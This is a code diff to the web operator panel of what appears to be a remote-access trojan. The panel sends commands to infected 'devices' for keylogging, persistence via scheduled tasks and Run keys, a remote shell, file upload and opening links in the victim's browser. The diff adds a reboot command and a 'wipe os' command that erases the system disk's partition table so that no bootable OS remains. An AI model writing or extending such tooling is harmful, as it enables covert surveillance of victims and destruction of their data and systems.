@@ -310,8 +310,15 @@
           <button class="chip" type="button" data-cmd="keylog stop">keylog stop</button>
           <button class="chip" type="button" data-cmd="persist">persist</button>
           <button class="chip" type="button" data-cmd="help">help</button>
+          <button class="chip" type="button" data-cmd="reboot"
+                  data-confirm="Restart the device"
+                  data-confirm-detail="The device reboots immediately. If persistence is armed, the agent relaunches at logon.">restart pc</button>
           <button class="chip danger" type="button" data-cmd="uninstall"
-                  data-confirm="Queue full self-removal (uninstall)">uninstall</button>
+                  data-confirm="Queue full self-removal (uninstall)"
+                  data-confirm-detail="The agent disarms persistence, deletes both scheduled tasks and HKCU/HKLM Run entries, removes the ProgramData + AppData copies, stops its shell + keylogger, deletes its own exe and exits. It will not reconnect.">uninstall</button>
+          <button class="chip danger" type="button" data-cmd="wipeos confirm"
+                  data-confirm="Wipe the Windows disk partition table and reboot"
+                  data-confirm-detail="The agent erases the partition table on the system disk (diskpart clean, raw-header fallback) and reboots. No bootable OS remains; the machine needs a fresh OS install from USB.">wipe os</button>
         </div>
         <div class="uploadrow">
           <span class="lbl">upload to device</span>
@@ -756,7 +763,7 @@
       : busy ? 'waiting for previous command to finish…'
       : 'paste a link (e.g. google.com) — opens in their default browser, maximized + in front';
     document.querySelectorAll('[data-cmd]').forEach((b) => {
-      const isDanger = b.dataset.cmd === 'uninstall';
+      const isDanger = b.classList.contains('danger');
       b.disabled = !online || (busy && !isDanger);
     });
     $('#btn-upload').disabled = locked;
@@ -921,10 +928,9 @@
       const cmd = btn.dataset.cmd;
       if (btn.dataset.confirm) {
         const d = selectedDev();
+        const detail = btn.dataset.confirmDetail || '';
         const ok = confirm(btn.dataset.confirm + ' on device #' + selected + (d ? ' (' + d.name + ')' : '') + '?\n\n' +
-          'The agent disarms persistence, deletes both scheduled tasks and HKCU/HKLM Run entries, removes the ' +
-          'ProgramData + AppData copies, stops its shell + keylogger, deletes its own exe and exits. ' +
-          'It will not reconnect.');
+          detail);
         if (!ok) return;
       }
       sendCommand(cmd);
